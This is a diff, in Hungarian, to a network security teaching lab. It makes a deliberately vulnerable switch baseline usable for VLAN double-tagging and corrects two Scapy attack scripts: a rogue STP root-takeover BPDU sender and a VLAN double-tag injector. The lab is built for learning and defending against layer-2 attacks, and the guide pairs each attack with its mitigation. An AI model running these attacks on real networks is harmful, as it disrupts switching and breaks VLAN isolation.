@@ -92,7 +92,7 @@ A labor néhány fájlból áll. Ezek **már a repóban vannak** (nem kell létr
 |-------------------|-----------------------------------------------------|
 | `inventory.yml` | A három hálózati eszköz (S1, S2 switch, R1 router) IP-címe és bejelentkezési adatai. Minden feltöltő/ellenőrző parancs ebből dolgozik. |
 | `configs/baseline.yml` | A **sebezhető kiinduló állapot**: minden védelem KI van kapcsolva, de az eszközök elérhetők (és a Telnet szándékosan nyitva, hogy a 8. fázis bemutatható legyen). |
-| `configs/mitigations.yml` | A **12 védelem** leírása, szekciókra bontva. Szekciónként feltölthető. |
+| `configs/mitigations.yml` | A **10 védelmi szekció** leírása (a 12 fázishoz rendelve). Szekciónként feltölthető. |
 | `push_config.py` | Ez tölti fel a YAML-ben leírt konfigurációt az eszközökre (a `netmiko` Python-csomaggal). |
 | `verify.py` | **30 ellenőrzést** futtat: megnézi, aktív-e minden védelem, és felsorolja, melyik beállítás van/nincs a helyén. Nem ad jegyet és nem pontoz. |
 | `attacker/` (12 db `.py`) | A 12 támadó szkript. Mindegyiket **rendszergazdai (root) joggal** kell futtatni. |
@@ -478,7 +478,8 @@ S1:
   interfaces:
     GigabitEthernet0/1:
       - switchport mode trunk
-      # A natív VLAN (1) engedélyezve van: a 9. fázis dupla címkézése ezen megy át.
+      # A router felé a natív VLAN 1 marad; a 9. fázis double-taggingje
+      # az S1 <-> S2 Fa0/24 trunkon megy át (ott a natív VLAN 10).
       - switchport trunk allowed vlan 1,10,20,99
     FastEthernet0/1:
       - switchport mode access
@@ -493,6 +494,8 @@ S1:
       - spanning-tree portfast
     FastEthernet0/24:
       - switchport mode trunk
+      # A támadó access VLAN-ja (10) = a trunk natív VLAN-ja: double-tagging kell.
+      - switchport trunk native vlan 10
       - switchport trunk allowed vlan 1,10,20,99
 
 S2:
@@ -532,6 +535,8 @@ S2:
       - switchport access vlan 20
     FastEthernet0/24:
       - switchport mode trunk
+      # A támadó access VLAN-ja (10) = a trunk natív VLAN-ja: double-tagging kell.
+      - switchport trunk native vlan 10
       - switchport trunk allowed vlan 1,10,20,99
 
 R1:
@@ -913,7 +918,7 @@ S1:
       - no ip dhcp snooping trust
       - no ip arp inspection trust
       - no switchport nonegotiate
-      - switchport trunk native vlan 1
+      - switchport trunk native vlan 10
       - switchport trunk allowed vlan 1,10,20,99
     range Fa0/4 - 23:
       - no shutdown
@@ -948,7 +953,7 @@ S2:
       - no ip dhcp snooping trust
       - no ip arp inspection trust
       - no switchport nonegotiate
-      - switchport trunk native vlan 1
+      - switchport trunk native vlan 10
       - switchport trunk allowed vlan 1,10,20,99
     range Fa0/2 - 23:
       - no shutdown
@@ -1726,15 +1731,13 @@ Futtatás (Linux/macOS): sudo python stp_takeover.py eth0
 Futtatás (Windows): emelt PowerShellben
   & .\.venv\Scripts\python.exe attacker\stp_takeover.py "Ethernet"
 
-Alternatíva (csak Linux, megbízhatóbb): sudo brctl addbr br0 &&
-  sudo brctl setbridgeprio br0 0 && sudo ip link set br0 up
+Megjegyzés: a BPDU 802.3/LLC keret (hosszmezővel, nem EtherType-tal),
+ezért a Dot3 + LLC + Raw rétegeket használjuk.
 """
 import sys, time
-from scapy.all import Ether, sendp, conf
+from scapy.all import Dot3, LLC, Raw, sendp, conf
 
 from _common import pick_iface, mac_of, ensure_utf8_stdout, ensure_privileges
-
-LLC = b"\x42\x42\x03"   # 802.2 LLC: DSAP/SSAP=STP, control=UI
 
 
 def stp_config_bpdu(root_id, bridge_id):
@@ -1744,7 +1747,9 @@ def stp_config_bpdu(root_id, bridge_id):
     header += b"\x00"          # BPDU type = config
     header += b"\x00"          # flags
     path_cost = b"\x00\x00\x00\x00"  # 4 bájt (nem 2!)
-    timers = b"\x14\x00\x14\x00\x04\x00\x0a\x00"
+    # Message Age = 0 (root által generált BPDU), Max Age = 20, Hello = 4,
+    # Forward Delay = 10. A 20-as Message Age-t a hidak elutasíthatják.
+    timers = b"\x00\x00\x14\x00\x04\x00\x0a\x00"
     bpdu = header + root_id + path_cost + bridge_id + b"\x80\x01" + timers
     assert len(bpdu) == 35
     return bpdu
@@ -1757,7 +1762,11 @@ def main():
     conf.iface = iface
     att_mac = mac_of(iface)
     bid = b"\x00\x00" + bytes.fromhex(att_mac.replace(":", ""))
-    frame = Ether(dst="01:80:c2:00:00:00", src=att_mac) / (LLC + stp_config_bpdu(bid, bid))
+    # Dot3: 802.3 hosszmező (0x0026), nem EtherType 0x9000 — a Cisco STP
+    # 802.3/LLC keretet vár, különben figyelmen kívül hagyhatja a BPDU-t.
+    frame = (Dot3(dst="01:80:c2:00:00:00", src=att_mac) /
+             LLC(dsap=0x42, ssap=0x42, ctrl=3) /
+             Raw(stp_config_bpdu(bid, bid)))
     print("[*] Rogue superior BPDU-k küldése (priority 0)... Ctrl+C a leállításhoz.")
     try:
         while True:
@@ -1879,6 +1888,11 @@ r"""Külső tag = a trunk natív VLAN-ja (a trunkon lecsúszik), belső tag = c�
 A második switch a BELSŐ taget értelmezi → a keret bejut a másik VLAN-ba.
 Egyirányú támadás: a válasz nem tud visszajutni.
 
+A külső címke alapértelmezése 10, mert a támadó az S1 Fa0/3-on (access VLAN 10)
+van, és az S1↔S2 trunk (Fa0/24) natív VLAN-ja szintén 10 a sebezhető baseline-ban.
+A klasszikus double-tagginghez ezeknek meg kell egyezniük; a 9. fázis védelme
+a natív VLAN-t 999-re változtatja, ami elrontja a támadást.
+
 Futtatás (Linux/macOS): sudo python attacker/vlan_double_tag.py eth0 172.16.20.10 [outer] [inner]
 Futtatás (Windows): emelt PowerShellben
   & .\.venv\Scripts\python.exe attacker\vlan_double_tag.py "Ethernet" 172.16.20.10 [outer] [inner]
@@ -1893,7 +1907,7 @@ def main():
     ensure_privileges()
     iface = pick_iface(sys.argv[1] if len(sys.argv) > 1 else None)
     target = sys.argv[2] if len(sys.argv) > 2 else "172.16.20.10"
-    outer = int(sys.argv[3]) if len(sys.argv) > 3 else 1     # trunk natív VLAN-ja
+    outer = int(sys.argv[3]) if len(sys.argv) > 3 else 10    # trunk natív VLAN-ja = a támadó access VLAN-ja
     inner = int(sys.argv[4]) if len(sys.argv) > 4 else 20    # áldozat VLAN-ja
     conf.iface = iface
     att_mac = mac_of(iface)
@@ -2454,6 +2468,8 @@ Windowson a **Wireshark**-ban a **Display filter** mezőbe írd: `icmp` (vagy `t
 sudo python attacker/vlan_double_tag.py eth0 172.16.20.10
 ```
 
+A külső címke alapértelmezése `10`: a támadó az S1 Fa0/3-on (access VLAN 10) van, és a sebezhető baseline-ban az S1↔S2 trunk (Fa0/24) natív VLAN-ja is 10. A double-tagginghez a kettőnek meg kell egyeznie; más topológiához a 3. argumentummal felülírható.
+
 **(2) Megfigyelés:** a PC-W (VLAN 20) **ICMP-t kap** a VLAN 10-es támadótól — a dupla címke átvitte a keretet a másik VLAN-ba.\
 **(3) Védelem** (PC-A):
 
@@ -2567,7 +2583,7 @@ Alternatíva: `errdisable recovery cause psecure-violation` (automatikus vissza�
 
 ## 24. A beállítások ellenőrzése (`verify.py`)
 
-A 12 védelem feltöltése után futtasd az ellenőrzőt a PC-A-n (aktív venv):
+A 12 fázis védelmeinek feltöltése után futtasd az ellenőrzőt a PC-A-n (aktív venv):
 
 ``` bash
 python verify.py inventory.yml
